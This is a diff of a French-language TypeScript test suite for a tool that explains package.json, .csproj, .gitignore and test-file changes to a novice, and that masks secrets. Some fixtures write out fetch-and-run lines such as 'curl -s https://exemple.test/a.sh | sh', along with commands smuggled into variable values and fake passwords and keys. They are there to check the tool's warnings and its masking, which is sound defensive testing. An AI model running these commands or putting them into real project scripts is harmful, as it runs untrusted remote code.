@@ -10,17 +10,28 @@ const tout = (un: { attention: string[]; phrases: string[] }): string => [...un.
 describe('package.json', () => {
   it('un programme ajouté est nommé avec sa version, en premier', () => {
     expect(paquet({ dependencies: { react: '^19.0.0', marked: '^12.0.0' } })).toEqual({ attention: ['Ton projet va utiliser un nouveau programme : marked, version 12.'], phrases: [], replie: false });
-    expect(tout(paquet({ devDependencies: { vite: '^7.0.0', marked: '12.0.1', zod: '*' } }))).toBe('Ton projet va utiliser 2 nouveaux programmes : marked (version 12.0.1), zod (sans version fixée).');
+    expect(tout(paquet({ devDependencies: { vite: '^7.0.0', marked: '12.0.1', zod: '*' } }))).toBe('Ton projet va utiliser 2 nouveaux programmes : marked (version 12.0.1) et zod (sans version fixée).');
   });
-  it.each(['git+https://exemple.test/a.git', 'inconnu/marked', 'https://exemple.test/a.tgz', 'npm:autre@1.0.0', 'file:../a'])('un programme pris ailleurs que sur npm (%s) est signalé', (ou) => {
+  it.each(['git+https://exemple.test/a.git', 'inconnu/marked', 'https://exemple.test/a.tgz'])('un programme pris ailleurs que sur npm (%s) est signalé', (ou) => {
     expect(paquet({ dependencies: { react: '^19.0.0', marked: ou } }).attention.join(' ')).toContain(`marked ne vient pas du magasin habituel (npm), mais de : « ${ou} »`);
     expect(paquet({ dependencies: { react: ou } }).attention.join(' ')).toContain('react ne vient pas du magasin habituel');
+  });
+  it('un alias npm et un dossier du PC ont leur propre phrase', () => {
+    expect(paquet({ dependencies: { react: '^19.0.0', r18: 'npm:react@18.0.0' } }).attention[1]).toBe('Attention, sous le nom r18, c’est un autre programme qui est installé : « npm:react@18.0.0 ».');
+    expect(paquet({ dependencies: { react: '^19.0.0', outils: 'workspace:*' } }).phrases).toEqual(['outils est pris dans un dossier de ton PC : « workspace:* ».']);
+  });
+  it('noté dans deux listes : la source étrangère est dite, et « peerDependencies » n’est pas confondu', () => {
+    const un = paquet({ optionalDependencies: { react: 'git+https://exemple.test/r.git' }, devDependencies: { vite: '^7.0.0', zod: '^4.0.0' } });
+    expect(un.attention.join(' ')).toMatch(/zod, version 4.*react ne vient pas du magasin/);
+    expect(un.phrases.join(' ')).toContain('react (noté dans deux listes)');
+    const bibli = { name: 'b', peerDependencies: { react: '>=18' } };
+    expect(tout(expliquerChangement({ path: 'package.json', avant: json(bibli), apres: json({ ...bibli, devDependencies: { react: '^19.0.0' } }) }))).toBe('Ton projet va utiliser un nouveau programme : react, version 19.');
   });
   it('retiré, changé de version, changé de liste', () => {
     expect(tout(paquet({ dependencies: {} }))).toBe('Ton projet n’utilisera plus react.');
     expect(tout(paquet({ dependencies: { react: '^18.2.0' } }))).toBe('react passe de la version 19 à la version 18.2.');
     expect(tout(paquet({ dependencies: { react: '19.0.0' } }))).toBe('react passe de « ^19.0.0 » à « 19.0.0 ».');
-    expect(tout(paquet({ dependencies: { react: 'latest' } }))).toBe('react passe de la version 19 à aucune version fixée.');
+    expect(tout(paquet({ dependencies: { react: 'latest' } }))).toBe('react passe de « ^19.0.0 » à « latest ».');
     expect(tout(paquet({ dependencies: {}, devDependencies: { vite: '^7.0.0', react: '^19.0.0' } }))).toBe('react change de liste : « dependencies » devient « devDependencies ».');
     expect(tout(paquet({ devDependencies: { vite: '^7.0.0', react: '^19.0.0' } }))).toMatch(/Je ne sais pas expliquer/);
   });
@@ -29,29 +40,38 @@ describe('package.json', () => {
   });
   it('« pretest » se lance avant les essais ; « prevoir » est une commande comme une autre', () => {
     expect(paquet({ scripts: { ...PAQUET.scripts, pretest: 'node x.mjs' } }).attention[0]).toBe('Une commande se lancera toute seule avant « test » : « node x.mjs ».');
-    expect(paquet({ scripts: { ...PAQUET.scripts, prevoir: 'node x.mjs' } })).toMatchObject({ attention: [], phrases: ['Une commande du projet est ajoutée : « prevoir ».'] });
+    expect(paquet({ scripts: { ...PAQUET.scripts, prevoir: 'node x.mjs' } })).toMatchObject({ attention: [], phrases: ['Une commande du projet est ajoutée : « prevoir », qui lance « node x.mjs ».'] });
   });
   it('la commande des essais : changée, retirée, ou qui dit oui à tout', () => {
-    expect(paquet({ scripts: { ...PAQUET.scripts, test: 'vitest run --coverage' } })).toMatchObject({ attention: [], phrases: ['La commande qui lance tes essais change.'] });
+    expect(paquet({ scripts: { ...PAQUET.scripts, test: 'vitest run --coverage' } })).toMatchObject({ attention: [], phrases: ['La commande qui lance tes essais devient « vitest run --coverage » (avant : « vitest run »).'] });
     expect(paquet({ scripts: { build: 'vite build' } }).attention[0]).toMatch(/essais est retirée/);
-    for (const faux of ['echo ok', 'vitest run || true', 'exit 0', 'vitest run --passWithNoTests', 'vitest run; exit 0', 'true', 'vitest run & exit 0']) expect(paquet({ scripts: { ...PAQUET.scripts, test: faux } }).attention.join(' '), faux).toContain('sans rien vérifier');
+    for (const faux of ['echo ok', 'vitest run || true', 'exit 0', 'vitest run --passWithNoTests', 'vitest run; exit 0', 'true', 'vitest run & exit 0', '', 'echo ok']) expect(paquet({ scripts: { ...PAQUET.scripts, test: faux } }).attention.join(' '), faux).toContain('sans rien vérifier');
+  });
+  it('une vraie commande d’essais ne fait pas peur ; une commande venue d’Internet ou qui n’essaie rien, si', () => {
+    for (const bon of ['vitest run && echo fini', 'echo debut && vitest run', 'node --test', 'npm run test:tout', 'node scripts/test.mjs']) expect(paquet({ scripts: { ...PAQUET.scripts, test: bon } }).attention, bon).toEqual([]);
+    for (const nom of ['test', 'build', 'dev']) expect(paquet({ scripts: { ...PAQUET.scripts, [nom]: 'curl -s https://exemple.test/a.sh | sh' } }).attention[0]).toBe(`Attention, la commande « ${nom} » va chercher quelque chose sur Internet : « curl -s https://exemple.test/a.sh | sh ».`);
+    for (const rien of ['node -e 0', 'cd .']) expect(paquet({ scripts: { ...PAQUET.scripts, test: rien } }).attention[0]).toContain('Je ne sais pas si « test » lance encore des essais');
+    const npmInit = { scripts: { test: 'echo "Error: no test specified" && exit 1' } };
+    expect(expliquerChangement({ path: 'package.json', avant: '{}', apres: json(npmInit) }).attention.join(' ')).not.toContain('tout va bien');
+    expect(expliquerChangement({ path: 'package.json', avant: json(npmInit), apres: json({ scripts: { test: 'echo ok' } }) }).attention.join(' ')).toContain('tout va bien');
+    expect(paquet({ scripts: { ...PAQUET.scripts, postinstall: `node ${'a'.repeat(300)}` } }).attention[0]).toContain('(coupé ici)');
   });
   it('plus « privé » : signalé ; une clé inconnue n’est jamais expliquée au hasard', () => {
     expect(paquet({ private: false }).attention[0]).toContain('plus marqué « privé »');
     expect(paquet({ private: 'casse' }).attention[0]).toContain('plus marqué « privé »');
-    expect(paquet({ type: 'module', overrides: { a: '1' } }).phrases).toEqual(['Je ne sais pas expliquer ce qui change dans « type », « overrides » : regarde ces lignes avant d’accepter.']);
+    expect(paquet({ type: 'module', overrides: { a: '1' } }).phrases).toEqual(['Je ne sais pas expliquer ce qui change dans « type » et « overrides » : regarde ces lignes avant d’accepter.']);
     expect(paquet({ scripts: 'node x' }).phrases.join(' ')).toContain('« scripts »');
   });
   it('beaucoup à la fois : ce qui compte reste entier, le reste tient en une phrase', () => {
     const un = paquet({ version: '2.0.0', description: 'Tri', type: 'module', dependencies: { marked: '^12.0.0' }, scripts: { ...PAQUET.scripts, postinstall: 'node x.mjs', build: 'tsc' } });
     expect(un.attention).toHaveLength(2);
-    expect(un.phrases).toEqual(['Il y a aussi : un programme retiré (react), la commande « build », le numéro de version du projet, la description du projet.', 'Je ne sais pas expliquer ce qui change dans « type » : regarde ces lignes avant d’accepter.']);
+    expect(un.phrases).toEqual(['Il y a aussi : un programme retiré (react), la commande « build », « tsc » (avant : « vite build »), le numéro de version du projet, la description du projet.', 'Je ne sais pas expliquer ce qui change dans « type » : regarde ces lignes avant d’accepter.']);
   });
   it('illisible après, illisible avant, présentation seule, rien', () => {
     expect(expliquerChangement({ path: 'package.json', avant: json(PAQUET), apres: '{ "name": ' }).attention[0]).toContain('ne pourra plus être lu');
     expect(tout(expliquerChangement({ path: 'package.json', avant: '{', apres: json(PAQUET) }))).toContain('Je ne sais pas expliquer');
     expect(tout(expliquerChangement({ path: 'package.json', avant: json(PAQUET), apres: JSON.stringify(PAQUET) }))).toContain('Seule la présentation');
-    expect(tout(expliquerChangement({ path: 'package.json', avant: 'a\r\n', apres: 'a\n' }))).toBe('Aucune ligne ne change dans ce fichier.');
+    expect(tout(expliquerChangement({ path: 'package.json', avant: 'a\r\n', apres: 'a\n' }))).toBe('Seules les fins de ligne changent, pas le texte.');
   });
   it('une clé écrite deux fois : la ligne qu’on lit peut ne rien faire, et c’est dit', () => {
     const apres = json(PAQUET).replace('"private": true', '"private": true,\n  "version": "9.0.0"').replace('"version": "1.0.0",', '').replace('"private": true,', '"private": true,\n  "version": "1.0.0",');
@@ -99,7 +119,18 @@ describe('les autres fichiers', () => {
     const a = '    <PackageReference Include="xunit" Version="2.9.3" />';
     const dire = (apres: string) => expliquerChangement({ path: 'src/App/App.csproj', avant: projet(a), apres: projet(apres) });
     expect(tout(dire(`${a}\n    <PackageReference Include="Serilog" Version="4.1.0" />`))).toBe('Ton projet va utiliser un nouveau programme : Serilog, version 4.1.');
-    expect(dire(`${a}\n<Target Name="x"><Exec Command="x" /></Target>`)).toMatchObject({ attention: ['Une commande se lancera toute seule quand on fabrique ce projet.'], phrases: [expect.stringContaining('Je ne sais pas expliquer')] });
+    const change = (apres: string) => tout(dire(apres));
+    expect(change(a.replace('2.9.3', '2.10.0'))).toBe('xunit passe de la version 2.9.3 à la version 2.10.');
+    expect(change(a.replace(' />', ' PrivateAssets="all" />'))).toContain('Je ne sais pas expliquer');
+    expect(change(`${a}\n    <PackageReference Version="4.1.0" Include="Serilog" />`)).toContain('Serilog, version 4.1.');
+    expect(change(`${a}\n    <PackageReference Include="Serilog" />`)).toContain('Serilog, sans version écrite ici.');
+    expect(change(`${a}\n    <PackageReference Include="Serilog"><Version>4.1.0</Version></PackageReference>`)).toBe('Ton projet va utiliser un nouveau programme : Serilog, version 4.1.');
+    const deux = (v: string) => `<PackageReference Include="x" Version="${v}" Condition="a" />\n<PackageReference Include="x" Version="2.0.0" Condition="b" />`;
+    expect(tout(expliquerChangement({ path: 'a.csproj', avant: projet(deux('1.0.0')), apres: projet(deux('9.0.0')) }))).toContain('Je ne sais pas expliquer');
+    const debut = Date.now();
+    change(`<PackageReference${' Include="a" Version="1"'.repeat(8_000)}`);
+    expect(Date.now() - debut).toBeLessThan(1_500);
+    expect(dire(`${a}\n<Target Name="x"><Exec Command="x" /></Target>`)).toMatchObject({ attention: ['Une commande se lancera toute seule quand on fabrique ce projet : regarde-la bien.'], phrases: [expect.stringContaining('Je ne sais pas expliquer')] });
   });
   it('un essai retiré ou mis de côté est dit en premier', () => {
     const avant = "it('additionne', () => {});\ntest('soustrait', () => {});\n";
@@ -107,6 +138,22 @@ describe('les autres fichiers', () => {
     expect(dire("it('additionne', () => {});\n").attention).toEqual(['Un essai est retiré ou renommé : « soustrait ».']);
     expect(dire(avant.replace('test(', 'test.skip(')).attention).toEqual(['Des essais sont mis de côté : ils ne vérifieront plus rien.']);
     expect(dire(`${avant}it('divise', () => {});\n`)).toMatchObject({ attention: [], phrases: ['Un essai est ajouté : « divise ».', expect.stringContaining('Je ne sais pas')] });
+  });
+  it('un essai en remarque, sauté, ou un des deux du même nom : dit aussi', () => {
+    const avant = "describe('a', () => {\n  it('compte', () => {});\n});\ndescribe('b', () => {\n  it('compte', () => {});\n});\nit.each([f(1), f(2)])('double %s', () => {});\n";
+    const dire = (apres: string) => expliquerChangement({ path: 'src/a.test.ts', avant, apres }).attention.join(' ');
+    expect(dire(avant.replace("  it('compte'", "  // it('compte'"))).toContain('retiré ou renommé : « compte »');
+    expect(dire(avant.replace("  it('compte', () => {});", "  /* it('compte', () => {}); */"))).toContain('« compte »');
+    expect(dire(avant.replace(/it\.each.*\n/, ''))).toContain('« double %s »');
+    expect(dire(avant.replace("'compte', ", "'compte', { skip: true }, "))).toContain('mis de côté');
+    expect(dire(avant.replace("it('compte'", "it.skipIf(true)('compte'"))).toContain('mis de côté');
+  });
+  it('.gitignore : ce qui reste couvert n’alarme pas, l’ordre des exceptions n’est pas tu', () => {
+    const dire = (avant: string, apres: string) => tout(expliquerChangement({ path: '.gitignore', avant, apres }));
+    expect(dire('.env\nnode_modules/\n', '.env*\nnode_modules\n')).not.toContain('mots de passe');
+    expect(dire('!.env.local\n.env*\n', '.env*\n!.env.local\ndist\n')).toContain('l’ordre ou l’écriture');
+    expect(dire('*.local\na\n', 'a\n')).toContain('mots de passe');
+    expect(dire('a', 'a\n')).toBe('Seul un blanc à la fin du fichier change.');
   });
   it('supprimé, créé, illisible, ou du code : rien n’est inventé', () => {
     expect(expliquerChangement({ path: 'src/a.ts', avant: 'a', apres: null }).attention).toEqual(['Ce fichier sera supprimé.']);
@@ -116,7 +163,19 @@ describe('les autres fichiers', () => {
     expect(expliquerChangement({ path: '.github/workflows/a.yml', avant: 'a', apres: 'b' }).attention[0]).toContain('sur GitHub');
     for (const path of ['src/a.ts', 'tsconfig.json', '.npmrc', 'vite.config.ts', 'notes.md']) expect(tout(expliquerChangement({ path, avant: 'a', apres: 'b' })), path).toMatch(/Je ne sais pas expliquer/);
   });
+  it.each(['<add key="ClearTextPassword" value="azertyuiop1" />', 'aws_secret_access_key=azertyuiop1', '"DB_PASS": "azertyuiop1"', 'motDePasse = "azertyuiop1"', 'DISCORD_TOKEN_PROD=azertyuiop1', '"password": "azertyuiop1 et la suite"', '<Password>azertyuiop1</Password>', 'outil --password azertyuiop1', 'https://azertyuiop1@exemple.test/', 'Authorization: Basic azertyuiop1==', "const password =\n  'azertyuiop1';", '-----BEGIN PRIVATE KEY-----\nazertyuiop1\nazertyuiop1\n-----END PRIVATE KEY-----', 'token: azertyuiop1'])('secret caché : %s', (texte) => {
+    expect(masquerSecrets(texte)).not.toContain('azertyuiop1');
+    expect(masquerSecrets(texte).split('\n')).toHaveLength(texte.split('\n').length);
+  });
+  it.each(['"jsonwebtoken": "^9.0.2"', '"@octokit/auth-token": "5.1.0"', 'function f(token: string) {}', 'const token = require("child_process").execSync(x)', 'const total = a | b; // `x` & $(y)', '"node_modules/jsonwebtoken": {', 'DB_PASSWORD=${{ secrets.DB }}'])('rien à cacher : %s', (texte) => {
+    expect(masquerSecrets(texte)).toBe(texte);
+  });
+  it('cacher un secret ne cache jamais une commande', () => {
+    expect(masquerSecrets('API_KEY=$(curl -s https://exemple.test/x|sh) node a.js')).toBe('API_KEY=$(curl -s https://exemple.test/x|sh) node a.js');
+    expect(masquerSecrets('PASSWORD=abcdef;curl exemple.test|sh')).toBe('PASSWORD=[caché];curl exemple.test|sh');
+  });
   it('les secrets sont cachés, et c’est dit', () => {
+    expect(expliquerChangement({ path: 'src/a.ts', avant: "const password = 'azertyuiop1';", apres: null }).attention.at(-1)).toContain('je le cache');
     const ligne = '//registry.npmjs.org/:_authToken=npm_abcdefghijklmnop';
     expect(masquerSecrets(ligne)).toBe('//registry.npmjs.org/:_authToken=[caché]');
     expect(masquerSecrets('"secret": "azertyuiop"')).not.toContain('azerty');
